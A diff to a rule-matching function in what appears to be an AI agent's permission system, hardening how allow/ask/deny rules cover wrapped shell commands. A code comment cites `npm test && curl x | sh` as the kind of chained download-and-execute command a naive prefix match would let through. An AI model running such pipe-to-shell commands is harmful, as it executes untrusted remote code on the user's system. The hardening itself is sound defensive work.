@@ -16,7 +16,7 @@ import path from "node:path";
 import { parse as parseYaml, stringify as stringifyYaml } from "yaml";
 import type { ToolCall } from "../backends/types.js";
 import { parse as parseCommand } from "../risk/command.js";
-import { unwrapShell } from "../risk/unwrap.js";
+import { raisedInner, unwrapShell } from "../risk/unwrap.js";
 import { unwrapWrapper } from "../risk/wrappers.js";
 
 export type RuleBehavior = "allow" | "ask" | "deny";
@@ -146,12 +146,15 @@ export function ruleMatches(rule: Rule, call: ToolCall): boolean {
   if (call.kind === "shell") {
     // A rule covers the command inside a shell wrapper, as the Risk Engine judges it (T-103.9).
     const cmd = unwrapShell(typeof call.args.command === "string" ? call.args.command : "");
-    const segs = segmentViews(cmd);
+    // `ash -c "…"` is read twice, as the whole line and as the command inside: allow must cover both, ask / deny either (T-256).
+    const inner = raisedInner(cmd);
+    const lines = inner === null ? [cmd] : [cmd, inner];
+    const segs = lines.flatMap(segmentViews);
     // Allow: every segment must match on its own (a prefix match on the whole line would let
     // `npm test && curl x | sh` through), and a wrapper does not count: the command inside must match.
     // Ask / deny: any segment, any wrapper layer of it, or the whole line.
     if (rule.behavior === "allow") return segs.every((s) => shellMatches(spec, s.inner ?? s.text));
-    return shellMatches(spec, cmd) || segs.some((s) => shellMatches(spec, s.text) || s.layers.some((l) => shellMatches(spec, l)));
+    return lines.some((l) => shellMatches(spec, l)) || segs.some((s) => shellMatches(spec, s.text) || s.layers.some((l) => shellMatches(spec, l)));
   }
   if (tool === "WebFetch" || tool === "WebSearch") {
     const url = typeof call.args.url === "string" ? call.args.url : "";
